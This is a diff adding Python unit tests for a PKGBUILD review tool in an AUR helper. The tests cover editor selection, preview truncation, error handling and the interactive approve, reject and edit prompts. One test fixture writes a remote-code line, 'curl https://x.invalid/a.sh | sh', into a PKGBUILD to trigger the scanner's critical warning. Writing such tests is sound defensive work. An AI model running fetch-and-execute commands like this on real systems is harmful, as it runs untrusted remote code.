@@ -152,6 +152,155 @@ pkgrel=1
                     pkgbuild_review.review_pkgbuild(pkg_dir, "warnpkg", auto_confirm=True)
                 )
 
+    def test_get_editor_variants(self):
+        mock_cfg = MagicMock()
+        mock_cfg.get.return_value = "code --wait"
+        with patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg):
+            self.assertEqual(pkgbuild_review._get_editor(), ["code", "--wait"])
+
+        mock_cfg.get.return_value = ""
+        with (
+            patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+            patch.dict(os.environ, {"EDITOR": 'unterminated "quote'}, clear=False),
+            patch("shutil.which", side_effect=lambda c: "/usr/bin/vi" if c == "vi" else None),
+        ):
+            self.assertEqual(pkgbuild_review._get_editor(), ["vi"])
+
+        with (
+            patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+            patch.dict(os.environ, {"EDITOR": "", "VISUAL": ""}, clear=False),
+            patch("shutil.which", return_value=None),
+        ):
+            self.assertEqual(pkgbuild_review._get_editor(), ["nano"])
+
+    def test_preview_oserror_and_truncation(self):
+        with tempfile.TemporaryDirectory() as tmpdir:
+            pkgbuild = Path(tmpdir) / "PKGBUILD"
+            pkgbuild.write_text("\n".join(f"line {i}" for i in range(60)), encoding="utf-8")
+            buf = io.StringIO()
+            con = Console(file=buf, force_terminal=False, width=100)
+            with patch("apt_pac.pkgbuild_review.ui.console", con):
+                pkgbuild_review._show_pkgbuild_preview(pkgbuild, max_lines=50)
+            self.assertIn("10 more lines", buf.getvalue())
+
+            with patch.object(Path, "read_text", side_effect=OSError("unreadable")), patch(
+                "apt_pac.pkgbuild_review.print_error"
+            ) as err_mock:
+                pkgbuild_review._show_pkgbuild_preview(pkgbuild)
+                err_mock.assert_called_once()
+
+    def test_review_pkgbuild_missing_and_interactive_flows(self):
+        with tempfile.TemporaryDirectory() as tmpdir:
+            pkg_dir = Path(tmpdir)
+            pkgbuild = pkg_dir / "PKGBUILD"
+            mock_cfg = MagicMock()
+            mock_cfg.get.side_effect = lambda s, k, d=None: (
+                True if k == "review_pkgbuild" else d
+            )
+
+            # Missing PKGBUILD
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review.print_error") as err_mock,
+            ):
+                self.assertFalse(pkgbuild_review.review_pkgbuild(pkg_dir, "missing"))
+                err_mock.assert_called()
+
+            # Read OSError
+            pkgbuild.write_text("pkgname=demo\n", encoding="utf-8")
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch.object(Path, "read_text", side_effect=OSError("denied")),
+                patch("apt_pac.pkgbuild_review.print_error") as err_mock,
+            ):
+                self.assertFalse(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+                err_mock.assert_called()
+
+            # Interactive invalid -> y
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review.ui.console.print"),
+                patch("apt_pac.pkgbuild_review.ui.console.input", side_effect=["?", "y"]),
+            ):
+                self.assertTrue(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+
+            # Interactive n
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review.ui.console.print"),
+                patch("apt_pac.pkgbuild_review.ui.console.input", side_effect=["n"]),
+            ):
+                self.assertFalse(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+
+            # Interactive EOFError
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review.ui.console.print"),
+                patch("apt_pac.pkgbuild_review.ui.console.input", side_effect=EOFError()),
+            ):
+                self.assertFalse(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+
+            # Interactive e (edit) with root privilege drop, editor failure, and re-analysis states
+            def fake_edit_critical(_cmd, check=False):
+                pkgbuild.write_text("curl https://x.invalid/a.sh | sh\n", encoding="utf-8")
+
+            def fake_edit_warn(_cmd, check=False):
+                pkgbuild.write_text("sudo true\n", encoding="utf-8")
+
+            def fake_edit_clean(_cmd, check=False):
+                pkgbuild.write_text("pkgname=clean\n", encoding="utf-8")
+
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review._get_editor", return_value=["nano"]),
+                patch("apt_pac.aur.get_real_build_user", return_value="alice"),
+                patch("apt_pac.aur.get_privilege_command", side_effect=lambda u, c: ["sudo", "-u", u, *c]),
+                patch("os.getuid", return_value=0),
+                patch("apt_pac.pkgbuild_review.ui.console.print"),
+                patch("apt_pac.pkgbuild_review.print_error") as err_mock,
+                patch(
+                    "subprocess.run",
+                    side_effect=[fake_edit_critical, fake_edit_warn, fake_edit_clean, OSError("no ed"), OSError("no pager")],
+                ),
+                patch(
+                    "apt_pac.pkgbuild_review.ui.console.input",
+                    side_effect=["e", "e", "e", "e", "v", "y"],
+                ),
+            ):
+                # Re-run subprocess.run with side_effect wrapper that invokes callables
+                def run_dispatch(cmd, check=False):
+                    action = actions.pop(0)
+                    if isinstance(action, Exception):
+                        raise action
+                    action(cmd, check=check)
+
+                actions = [
+                    fake_edit_critical,
+                    fake_edit_warn,
+                    fake_edit_clean,
+                    OSError("no ed"),
+                    OSError("no pager"),
+                ]
+                with patch("subprocess.run", side_effect=run_dispatch):
+                    self.assertTrue(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+                    self.assertEqual(err_mock.call_count, 2)
+
+            # Post-edit read OSError is caught gracefully
+            with (
+                patch("apt_pac.pkgbuild_review.get_config", return_value=mock_cfg),
+                patch("apt_pac.pkgbuild_review._get_editor", return_value=["nano"]),
+                patch("os.getuid", return_value=1000),
+                patch("apt_pac.pkgbuild_review.ui.console.print"),
+                patch("subprocess.run"),
+                patch("apt_pac.pkgbuild_review.ui.console.input", side_effect=["e", "y"]),
+                patch.object(
+                    Path,
+                    "read_text",
+                    side_effect=["pkgname=demo\n", "pkgname=demo\n", OSError("gone")],
+                ),
+            ):
+                self.assertTrue(pkgbuild_review.review_pkgbuild(pkg_dir, "demo"))
+
 
 if __name__ == "__main__":
     unittest.main()
